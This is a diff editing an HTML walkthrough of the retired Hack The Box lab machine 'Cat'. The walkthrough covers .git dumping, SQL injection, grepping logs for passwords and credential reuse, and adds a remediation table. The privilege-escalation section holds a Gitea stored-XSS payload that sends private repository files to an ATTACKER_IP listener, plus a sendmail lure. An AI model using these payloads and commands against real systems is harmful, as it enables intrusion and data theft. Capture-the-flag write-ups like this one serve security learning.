@@ -1317,7 +1317,7 @@ p a,li a,td a{overflow-wrap:anywhere;word-break:break-word}
     </div>
     <div class="card draft-content">
 <p><strong>TL;DR</strong></p>
-<p>Reconnaissance &amp; port/web fuzzing (<code>cat.htb</code>) → Exposed <code>.git</code> repository extraction → White-box code audit revealing stored XSS &amp; SQLite SQL injection → Dumping &amp; cracking user password hashes (<code>rosa</code>) → <code>/var/log</code> enumeration (<code>adm</code> group) yielding credentials for <code>axel</code> → Local Gitea <code>1.22.0</code> XSS/CSRF exfiltration via <code>sendmail</code> (<code>jobert@cat.htb</code>) → Credential reuse to <code>root</code>.</p>
+<p>Reconnaissance &amp; port/web fuzzing (<code>cat.htb</code>) → Exposed <code>.git</code> repository extraction → White-box code audit revealing stored XSS &amp; SQLite SQL injection → Dumping &amp; cracking user password hashes (<code>rosa</code>) → <code>/var/log</code> enumeration (<code>adm</code> group) yielding credentials for <code>axel</code> → Local Gitea <code>1.22.0</code> stored-XSS exfiltration via <code>sendmail</code> (<code>jobert@cat.htb</code>) → Credential reuse to <code>root</code>.</p>
 <hr />
     </div>
     <section id="s1" class="card">
@@ -1339,7 +1339,7 @@ p a,li a,td a{overflow-wrap:anywhere;word-break:break-word}
   -H "User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:128.0) Gecko/20100101 Firefox/128.0" \
   -H "Upgrade-Insecure-Requests: 1" \
   -H "Accept-Language: en-US,en;q=0.5" \
-  -u '[http://cat.htb/](http://cat.htb/)' \
+  -u 'http://cat.htb/' \
   -w /usr/share/seclists/Discovery/Web-Content/common.txt \
   -t 16</code></pre>
 <p>Enumeration uncovers an /uploads directory and an exposed /.git/ directory directly in the web root.</p>
@@ -1348,6 +1348,10 @@ p a,li a,td a{overflow-wrap:anywhere;word-break:break-word}
     <section id="s2" class="card">
       <h2>2. Source code recovery &amp; white-box analysis</h2>
       <div class="draft-content">
+<p>Because <code>/.git/</code> is exposed over HTTP, we dump the repository and extract its files offline for source code review:</p>
+<pre class="term"><code><span class="p">$</span> git-dumper http://cat.htb/.git/ loot/git-dumped/
+<span class="p">$</span> /path/to/GitTools/Extractor/extractor.sh loot/git-dumped/ loot/file_dump_git</code></pre>
+<p>Reviewing the extracted application code highlights several key security findings:</p>
 <h3>Admin Authorization Checks</h3>
 <p>Privileged actions (such as administrative views and approving/accepting submissions) enforce access checks, making direct account creation under privileged names like axel insufficient on its own.</p>
 <h3>Image Validation &amp; File Handling</h3>
@@ -1379,18 +1383,26 @@ p a,li a,td a{overflow-wrap:anywhere;word-break:break-word}
     <section id="s4" class="card">
       <h2>4. Lateral movement to axel (/var/log enumeration)</h2>
       <div class="draft-content">
-
+<h3>Reading /var/log via the adm Group</h3>
+<p>Checking rosa's group memberships shows membership in <code>adm</code>, which grants read access to system logs under <code>/var/log</code>. Searching log files for credential strings points to <code>/var/log/installer/autoinstall-user-data</code> and surrounding log entries:</p>
+<pre class="term"><code><span class="p">$</span> id
+<span class="p">$</span> grep "password" -ri /var/log</code></pre>
+<h3>Moving from rosa to axel</h3>
+<p>While a password hash found in the installer log does not crack immediately with rockyou.txt, inspecting nearby log lines reveals a cleartext password reused for <code>axel</code>. Authenticating as axel moves us to the next user context:</p>
+<pre class="term"><code><span class="p">$</span> su - axel
+<span class="c"># or ssh axel@cat.htb</span></code></pre>
       </div>
     </section>
     <section id="s5" class="card">
       <h2>5. Privilege escalation to root (Gitea 1.22.0 XSS + sendmail)</h2>
       <div class="draft-content">
 <h3>Discovering Local Gitea (127.0.0.1:3000) &amp; Mail Context</h3>
-<p>Enumerating axel's account and /var/mail/axel shows mail/workflow references involving jobert@cat.htb and an internal Gitea 1.22.0 service running locally on port 3000.We set up local port forwarding over SSH to reach Gitea from our attacking machine:</p>
+<p>Enumerating axel's account and /var/mail/axel shows mail/workflow references involving jobert@cat.htb and an internal Gitea 1.22.0 service running locally on port 3000. We set up local port forwarding over SSH to reach Gitea from our attacking machine:</p>
 <pre class="term"><code><span class="p">$</span> ssh -L 1337:localhost:3000 rosa@cat.htb</code></pre>
 <p>Logging into Gitea as axel confirms access to the web interface, while private repositories such as administrator/Employee-management are not directly readable by axel.</p>
 <h3>Stored XSS in Repository Description + sendmail Trigger</h3>
-<p>Gitea 1.22.0 is affected by stored XSS in repository descriptions (referenced in EDB-52077). When a user/bot (jobert@cat.htb) visits a crafted repository link sent via sendmail, JavaScript executes in their browser session and can fetch internal resources from http://localhost:3000/administrator/Employee-management/... and exfiltrate them to our listener. Start a listener on the attacker machine (nc -nlvp 4242) and create a repository under axel with an XSS payload in the description targeting files in administrator/Employee-management (such as README.md, file listings, or index.php):</p>
+<p>Gitea 1.22.0 is affected by stored XSS in repository descriptions (EDB-52077; a stored XSS in this version is also tracked as CVE-2024-6886, patched in Gitea 1.22.1). This is stored cross-site scripting, not CSRF: the payload is saved in the repository description and executes in the browser of any user who views it. When a user/bot (jobert@cat.htb) visits a crafted repository link sent via sendmail, JavaScript executes in their browser session and can fetch internal resources from http://localhost:3000/administrator/Employee-management/... and exfiltrate them to our listener. Start a listener on the attacker machine and create a repository under axel with an XSS payload in the description targeting files in administrator/Employee-management (such as README.md, file listings, or index.php):</p>
+<pre class="term"><code><span class="p">$</span> nc -nlvp 4242</code></pre>
 <pre class="term"><code>&lt;a href='javascript:fetch("http://localhost:3000/administrator/Employee-management/raw/branch/main/index.php").then(r=&gt;r.text()).then(data=&gt;fetch("http://&lt;ATTACKER_IP&gt;:4242/?d="+encodeURIComponent(btoa(unescape(encodeURIComponent(data))))));'&gt;42&lt;/a&gt;</code></pre>
 <p>Send a mail containing the repository URL to jobert@cat.htb via sendmail:</p>
 <pre class="term"><code><span class="p">$</span> echo -e "Subject: 42\n\nhttp://localhost:3000/axel/test" &gt; /tmp/mail
@@ -1398,8 +1410,8 @@ p a,li a,td a{overflow-wrap:anywhere;word-break:break-word}
 <h3>Exfiltrating index.php &amp; Escalating to root</h3>
 <p>When the link is visited, the listener receives the Base64-encoded response. Decoding the exfiltrated index.php source code exposes credentials that are reused for the root account, allowing us to switch to root and read root.txt:</p>
 <pre class="term"><code><span class="c"># Decode received `d` parameter locally to inspect index.php</span>
-su - root
-cat /root/root.txt
+<span class="p">$</span> su - root
+<span class="p">$</span> cat /root/root.txt
 <span class="c"># Flag: ################</span></code></pre>
       </div>
     </section>
@@ -1416,9 +1428,15 @@ cat /root/root.txt
       </div>
     </section>
     <section id="s7" class="card">
-      <h2>7. Mitigations &amp; lessons learned</h2>
+      <h2>7. Findings, impact &amp; remediation</h2>
       <div class="draft-content">
-<ul><li><strong>Prevent Source &amp; Metadata Exposure.</strong> Block access to .git directories and exclude version-control metadata and sensitive installer/log artifacts from accessible locations.</li><li><strong>Use Parameterized Queries &amp; Output Encoding.</strong> Always use prepared statements for SQL queries (including SQLite), sanitize/encode user content on render, and set HttpOnly and SameSite flags on session cookies.</li><li><strong>Patch Services &amp; Eliminate Password Reuse.</strong> Upgrade Gitea beyond 1.22.0 to fix stored XSS flaws, restrict internal services/mail workflows appropriately, and enforce unique passwords across users, applications, and root.</li></ul>
+<table class="sv-table"><thead><tr><th>Finding</th><th>Impact</th><th>Remediation</th></tr></thead><tbody>
+<tr><td>Exposed <code>.git</code> directory in the web root</td><td>Full application source disclosure; the white-box audit reveals the SQL injection and stored XSS flaws below.</td><td>Block access to version-control metadata at the web server and exclude it from deployments.</td></tr>
+<tr><td>Stored XSS in contest submissions; session cookies without <code>HttpOnly</code></td><td>Session cookie theft when an administrator reviews a malicious entry.</td><td>Encode user-supplied content on render and set <code>HttpOnly</code> and <code>SameSite</code> flags on session cookies.</td></tr>
+<tr><td>Non-parameterized SQLite query</td><td>SQL injection: dump of the <code>users</code> table and offline cracking of the MD5 password hashes.</td><td>Use prepared statements for every database query, including SQLite.</td></tr>
+<tr><td>Credentials in installer logs readable via the <code>adm</code> group; password reuse</td><td>Lateral movement from <code>rosa</code> to <code>axel</code>.</td><td>Scrub credentials from installer and log artifacts; enforce unique passwords across users.</td></tr>
+<tr><td>Gitea 1.22.0 stored XSS (EDB-52077; see CVE-2024-6886) plus internal mail workflow</td><td>Script execution in jobert's browser session; exfiltration of private repository source; credentials reused for <code>root</code>.</td><td>Upgrade Gitea to 1.22.1 or later, restrict internal services and mail workflows, and never reuse passwords across applications and root.</td></tr>
+</tbody></table>
       </div>
     </section>
     <section id="achievement" class="card">
@@ -1435,9 +1453,9 @@ cat /root/root.txt
     <section id="references" class="card">
       <h2>References</h2>
       <ul>
-        <li><a href="https://nvd.nist.gov/vuln/detail/CVE-2024-6886" rel="noopener">CVE-2024-6886</a> (Gitea stored XSS, fixed after 1.22.0)</li>
+        <li><a href="https://nvd.nist.gov/vuln/detail/CVE-2024-6886" rel="noopener">CVE-2024-6886</a> (Gitea stored XSS; affects 1.22.0, patched in 1.22.1)</li>
         <li><a href="https://www.exploit-db.com/exploits/52077" rel="noopener">Exploit-DB 52077</a> (Gitea 1.22.0 stored XSS)</li>
-        <li><a href="https://github.com/advisories/GHSA-4h4p-553m-46qh" rel="noopener">GitHub Security Advisory GHSA-4h4p-553m-46qh</a></li>
+        <li><a href="https://github.com/advisories/GHSA-4h4p-553m-46qh" rel="noopener">GitHub Security Advisory GHSA-4h4p-553m-46qh</a> (advisory for CVE-2024-6886)</li>
         <li><a href="https://app.hackthebox.com/machines/Cat" rel="noopener">Hack The Box: Cat</a> (retired machine)</li>
         <li><a href="https://profile.hackthebox.com/profile/019c50c2-1b66-726c-9c02-517ea6343702" rel="noopener">Svfear on Hack The Box</a> (proof of solve)</li>
       </ul>
